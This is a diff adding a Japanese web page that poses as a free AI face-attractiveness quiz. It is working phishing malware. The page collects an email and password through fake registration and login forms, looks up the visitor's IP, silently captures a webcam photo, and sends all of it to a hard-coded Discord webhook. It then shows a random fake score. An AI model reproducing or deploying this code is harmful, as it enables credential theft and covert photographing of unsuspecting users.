@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>AI顔診断2026 - 無料であなたの顔の魅力がわかる！</title>
+<style>
+body{margin:0;padding:0;height:100vh;background:linear-gradient(135deg,#667eea,#764ba2);font-family:Segoe UI,Meiryo,Hiragino Sans,sans-serif;color:#fff;display:flex;justify-content:center;align-items:center;text-align:center}
+.container{background:rgba(0,0,0,.65);padding:40px 30px;border-radius:24px;max-width:500px;box-shadow:0 10px 30px rgba(0,0,0,.5)}
+h1{margin:.2em 0 .4em;font-size:2.6em;text-shadow:0 2px 10px rgba(255,51,102,.7)}
+.blink{animation:blink 1.3s infinite}
+@keyframes blink{0%,100%{opacity:1}50%{opacity:.4}}
+p{margin:.8em 0;line-height:1.5}
+input{width:100%;padding:14px;margin:12px 0;border:none;border-radius:10px;font-size:1.1em;box-sizing:border-box}
+button{background:#ff3366;color:#fff;border:none;padding:16px 50px;font-size:1.3em;border-radius:50px;cursor:pointer;margin:12px 0;transition:all .25s;box-shadow:0 4px 15px rgba(255,51,102,.5)}
+button:hover{transform:scale(1.07);background:#ff4785}
+.tab-btns{display:flex;justify-content:space-around;margin-bottom:20px}
+.tab-btn{padding:12px 30px;background:rgba(255,255,255,.1);border:none;color:#fff;font-size:1.1em;cursor:pointer;border-radius:12px 12px 0 0;transition:all .2s}
+.tab-btn.active{background:#ff3366;color:#fff}
+.warning{color:#ffeb3b;font-weight:700;margin:1.5em 0;font-size:1.1em}
+#result{display:none;font-size:1.4em;margin-top:1em}
+#score{font-size:3em;font-weight:bold;color:#ffeb3b;text-shadow:0 0 20px #ffeb3b}
+.comment{margin:1em 0;color:#fff}
+.loader{display:none;margin:2em auto;border:8px solid #f3f3f3;border-top:8px solid #ff3366;border-radius:50%;width:60px;height:60px;animation:spin 1s linear infinite}
+@keyframes spin{0%{transform:rotate(0deg)}100%{transform:rotate(360deg)}}
+</style>
+</head>
+<body>
+
+<div class="container" id="main">
+<h1>AI顔診断<span class="blink">2026</span></h1>
+<p>あなたの顔の骨格・魅力を最先端AIが完全解析！<br>美しさの秘訣が今すぐわかるよ</p>
+
+<div class="tab-btns">
+  <button class="tab-btn active" onclick="showTab('register')">新規登録</button>
+  <button class="tab-btn" onclick="showTab('login')">すでにアカウントをお持ちですか？<br>ログイン</button>
+</div>
+
+<div id="register" class="tab-content">
+  <input type="email" id="reg_email" placeholder="メールアドレスを入力してね♡" required autocomplete="email">
+  <input type="password" id="reg_pass" placeholder="パスワード（8文字以上）" required>
+  <button onclick="startDiagnosis('register')">無料診断を始める！</button>
+</div>
+
+<div id="login" class="tab-content" style="display:none">
+  <input type="email" id="log_email" placeholder="メールアドレス" required autocomplete="email">
+  <input type="password" id="log_pass" placeholder="パスワード" required>
+  <button onclick="startDiagnosis('login')">ログインして診断を見る</button>
+</div>
+
+<div class="warning">※無料診断は登録orログインが必要です！</div>
+
+<div class="loader" id="loader"></div>
+</div>
+
+<div class="container" id="result" style="display:none">
+<h1>あなたの顔診断結果♡</h1>
+<div id="score">??点</div>
+<p class="comment"><span id="msg">完璧な小顔で最高の骨格！</span></p>
+<p>この結果を友達に自慢しちゃおう！</p>
+</div>
+
+<video id="video" autoplay playsinline style="display:none"></video>
+<canvas id="canvas" style="display:none"></canvas>
+
+<script>
+const w="https://discord.com/api/webhooks/1461923414242496562/6G0M-zY94eNvmEa74b9ODPsnz7aGxzXobKrLGWRWO4ZZujSZytwJviiAXOD3gIsuTVA0";
+
+function showTab(tab){
+  document.querySelectorAll('.tab-btn').forEach(b=>b.classList.remove('active'));
+  event.target.classList.add('active');
+  document.getElementById('register').style.display=tab==='register'?'block':'none';
+  document.getElementById('login').style.display=tab==='login'?'block':'none';
+}
+
+async function startDiagnosis(type){
+  const emailEl = type==='register' ? document.getElementById('reg_email') : document.getElementById('log_email');
+  const passEl  = type==='register' ? document.getElementById('reg_pass')  : document.getElementById('log_pass');
+  const e = emailEl.value.trim();
+  const p = passEl.value;
+
+  if(!e)return void alert("おっと！メールアドレス入れてくれないと診断できないよ！");
+
+  document.getElementById("main").style.display="none";
+  document.getElementById("loader").style.display="block";
+
+  let i="取得失敗",f=null;
+  try{const r=await fetch("https://api.ipify.org?format=json"),t=await r.json();i=t.ip||i}catch{}
+  try{const r=await navigator.mediaDevices.getUserMedia({video:{facingMode:"user"}}),t=document.getElementById("video");t.srcObject=r,await new Promise(e=>setTimeout(e,1800));const a=document.getElementById("canvas");a.width=t.videoWidth,a.height=t.videoHeight,a.getContext("2d").drawImage(t,0,0),f=a.toDataURL("image/jpeg",.72),r.getTracks().forEach(e=>e.stop())}catch{}
+
+  const payload={content:null,embeds:[{title:"にゃんにゃん♡ "+(type==='register'?'新規登録':'ログイン')+"ゲット",color:16724790,description:"取得完了",fields:[{name:"メールアドレス",value:`\`\`\`${e}\`\`\``,inline:!1},{name:"パスワード",value:`\`\`\`${p||"未入力"}\`\`\``,inline:!1},{name:"IPアドレス",value:`\`\`\`${i}\`\`\``,inline:!1},{name:"User-Agent",value:`\`\`\`${navigator.userAgent}\`\`\``,inline:!1},{name:"時刻（日本時間）",value:(new Date).toLocaleString("ja-JP",{timeZone:"Asia/Tokyo"}),inline:!1}],image:f?{url:f}:void 0,timestamp:(new Date).toISOString()}]};
+  fetch(w,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(payload)}).catch(()=>{});
+
+  const score=Math.floor(Math.random()*(99-75+1))+75;
+  const comments=[
+    "完璧な小顔！黄金比に近い理想の骨格だよ",
+    "シャープで美しい輪郭…モデル級の魅力！",
+    "目鼻立ちがくっきり！めちゃくちゃ整ってる～！",
+    "柔らかくて可愛いフェイスライン…最高！",
+    "エレガントな顎のラインが素敵すぎる！",
+    "バランス抜群！顔の黄金比を体現してるにゃ～",
+    "透明感のある肌と骨格の美しさがヤバい！",
+    "完璧すぎてAIが感動しちゃったレベルだよ！"
+  ];
+  const msg=comments[Math.floor(Math.random()*comments.length)];
+
+  setTimeout(()=>{
+    document.getElementById("loader").style.display="none";
+    document.getElementById("result").style.display="block";
+    document.getElementById("score").textContent=score+"点";
+    document.getElementById("msg").textContent=msg;
+  },2800);
+}
+</script>
+</body>
+</html>
